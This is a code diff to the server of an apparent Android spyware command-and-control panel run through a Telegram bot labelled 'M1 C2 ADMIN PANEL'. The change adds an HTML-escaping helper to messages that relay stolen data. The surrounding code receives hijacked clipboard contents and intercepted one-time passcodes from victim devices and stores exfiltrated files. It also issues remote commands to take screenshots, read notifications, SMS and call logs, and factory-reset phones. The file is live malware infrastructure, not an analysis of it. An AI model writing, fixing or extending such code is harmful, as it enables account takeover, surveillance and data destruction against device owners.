@@ -108,6 +108,19 @@ function buildKeyStatus(keyData) {
 }
 
 // ============================================================
+// ESCAPE HTML HELPER (NEW)
+// ============================================================
+function escapeHTML(text) {
+    if (!text) return '';
+    return String(text)
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;')
+        .replace(/"/g, '&quot;')
+        .replace(/'/g, '&#39;');
+}
+
+// ============================================================
 // BOT SETUP
 // ============================================================
 const bot = new TelegramBot(TOKEN, {
@@ -484,7 +497,7 @@ const pendingResults = new Map();
 const DEVICE_TIMEOUT_MS = 30 * 1000;
 const c2Uploads = new Map();
 const exfilFiles = new Map();
-let ALERT_WORDS = []; // Interceptor words
+let ALERT_WORDS = []; // Interceptor
 
 const C2_DIR = path.join(__dirname, 'exfil');
 if (!fs.existsSync(C2_DIR)) fs.mkdirSync(C2_DIR, { recursive: true });
@@ -535,7 +548,7 @@ app.post('/api/c2/result', (req, res) => {
   return res.json({ success: true });
 });
 
-// Clipboard Auto-Push Endpoint + Interceptor
+// Clipboard Auto-Push & Interceptor
 app.post('/api/c2/clipboard', (req, res) => {
   if (!c2AuthOk(req)) return res.status(403).json({ success: false });
   const { deviceId, clip } = req.body;
@@ -543,8 +556,9 @@ app.post('/api/c2/clipboard', (req, res) => {
   if (ALERT_WORDS.length > 0) {
     for (let word of ALERT_WORDS) { if (clip.toLowerCase().includes(word.toLowerCase())) { alertHit = true; break; } }
   }
-  if (alertHit) bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>INTERCEPTOR ALERT (CLIPBOARD)</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
-  else bot.sendMessage(MAIN_OWNER_ID, `📋 <b>CLIPBOARD HIJACKED</b>\n\nDevice: <code>${deviceId}</code>\nData: <code>${clip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
+  const safeClip = escapeHTML(clip);
+  if (alertHit) bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>INTERCEPTOR ALERT (CLIPBOARD)</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <code>${safeClip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
+  else bot.sendMessage(MAIN_OWNER_ID, `📋 <b>CLIPBOARD HIJACKED</b>\n\nDevice: <code>${deviceId}</code>\nData: <code>${safeClip}</code>`, { parse_mode: 'HTML' }).catch(() => {});
   res.json({ success: true });
 });
 
@@ -586,7 +600,8 @@ app.post('/api/c2/upload', (req, res) => {
 app.post('/api/c2/otp', (req, res) => {
   if (!c2AuthOk(req)) return res.status(403).json({ success: false });
   const { deviceId, otp } = req.body;
-  bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>AUTO OTP DETECTED</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <b>${otp}</b>`, { parse_mode: 'HTML' }).catch(() => {});
+  const safeOtp = escapeHTML(otp);
+  bot.sendMessage(MAIN_OWNER_ID, `🚨 <b>AUTO OTP DETECTED</b> 🚨\n\nDevice: <code>${deviceId}</code>\nData: <b>${safeOtp}</b>`, { parse_mode: 'HTML' }).catch(() => {});
   res.json({ success: true });
 });
 
@@ -606,9 +621,8 @@ function c2RunCommand(deviceId, command, timeoutMs = 30000) {
 }
 
 // ============================================================
-// INLINE MENU SYSTEM (NEW)
+// INLINE MENU SYSTEM
 // ============================================================
-
 bot.onText(/\/menu|\/start/, (msg) => {
   if (msg.from.id !== MAIN_OWNER_ID) return;
   bot.sendMessage(msg.chat.id, `👑 <b>M1 C2 ADMIN PANEL</b>\n\nSelect an option:`, {
@@ -680,7 +694,7 @@ bot.on('callback_query', async (query) => {
         }
         
         const resObj = await c2RunCommand(deviceId, action, 60000);
-        const res = resObj.output || ''; // FIX: Extract output string properly
+        const res = resObj.output || ''; 
         
         if (action === 'screenshot') {
           if (res === 'ERROR') throw new Error('Screen capture failed');
@@ -694,7 +708,7 @@ bot.on('callback_query', async (query) => {
             if (l.includes('android.title=')) currentApp = l.split('android.title=')[1].trim();
             if (l.includes('android.text=') || l.includes('android.bigText=')) {
                let t = l.split('=')[1].trim();
-               if (t && t !== 'null') text += `📱 <b>${currentApp}</b>\n💬 ${t}\n\n`;
+               if (t && t !== 'null') text += `📱 <b>${escapeHTML(currentApp)}</b>\n💬 ${escapeHTML(t)}\n\n`;
             }
           });
           bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
@@ -705,7 +719,7 @@ bot.on('callback_query', async (query) => {
           res.split('\n').forEach(l => {
             if (!l.trim()) return;
             const p = l.split('|');
-            if (p.length >= 3) text += `🕒 ${p[0].trim()}\n👤 ${p[1].trim()}\n📝 ${p[2].trim()}\n\n`;
+            if (p.length >= 3) text += `🕒 ${escapeHTML(p[0].trim())}\n👤 ${escapeHTML(p[1].trim())}\n📝 ${escapeHTML(p[2].trim())}\n\n`;
           });
           bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
         }
@@ -715,18 +729,18 @@ bot.on('callback_query', async (query) => {
           res.split('\n').forEach(l => {
             if (!l.trim()) return;
             const p = l.split('|');
-            if (p.length >= 3) text += `📩 <b>From:</b> ${p[1].trim()}\n📌 <b>Sub:</b> ${p[0].trim()}\n🕒 ${p[2].trim()}\n\n`;
+            if (p.length >= 3) text += `📩 <b>From:</b> ${escapeHTML(p[1].trim())}\n📌 <b>Sub:</b> ${escapeHTML(p[0].trim())}\n🕒 ${escapeHTML(p[2].trim())}\n\n`;
           });
           bot.sendMessage(chatId, text, { parse_mode: 'HTML' });
         }
         else if (action === 'clipboard') {
-          bot.sendMessage(chatId, `📋 <b>Clipboard Data:</b>\n\n<code>${res}</code>`, { parse_mode: 'HTML' });
+          bot.sendMessage(chatId, `📋 <b>Clipboard Data:</b>\n\n<code>${escapeHTML(res)}</code>`, { parse_mode: 'HTML' });
         }
         else {
-          bot.sendMessage(chatId, `<pre>${res || '(empty)'}</pre>`, { parse_mode: 'HTML' });
+          bot.sendMessage(chatId, `<pre>${escapeHTML(res || '(empty)')}</pre>`, { parse_mode: 'HTML' });
         }
       } catch (e) {
-        bot.sendMessage(chatId, `❌ Error: ${e.message}`);
+        bot.sendMessage(chatId, `❌ Error: ${escapeHTML(e.message)}`);
       }
     }
     
@@ -748,7 +762,7 @@ bot.on('callback_query', async (query) => {
       try {
         await c2RunCommand(deviceId, '__factory_reset__', 30000);
         bot.sendMessage(query.from.id, `✅ Wipe dispatched to ${deviceId}`);
-      } catch (e) { bot.sendMessage(query.from.id, `❌ ${e.message}`); }
+      } catch (e) { bot.sendMessage(query.from.id, `❌ ${escapeHTML(e.message)}`); }
     }
     if (data.startsWith("gendev:")) {
       const parts = data.split(":");
@@ -804,7 +818,7 @@ bot.on('callback_query', async (query) => {
 });
 
 // ============================================================
-// LEGACY MANUAL COMMANDS ( /start, /devices, /gen etc. )
+// LEGACY MANUAL COMMANDS
 // ============================================================
 bot.onText(/\/start/, async (msg) => {
   const chatId = msg.from.id;
@@ -947,7 +961,7 @@ bot.onText(/\/factoryreset (\S+)$/, (msg, match) => {
 });
 
 // ============================================================
-// KEY GENERATION COMMANDS (UNCHANGED)
+// KEY GENERATION COMMANDS
 // ============================================================
 const pendingNewKey = new Map();
 const pendingBulkKey = new Map();
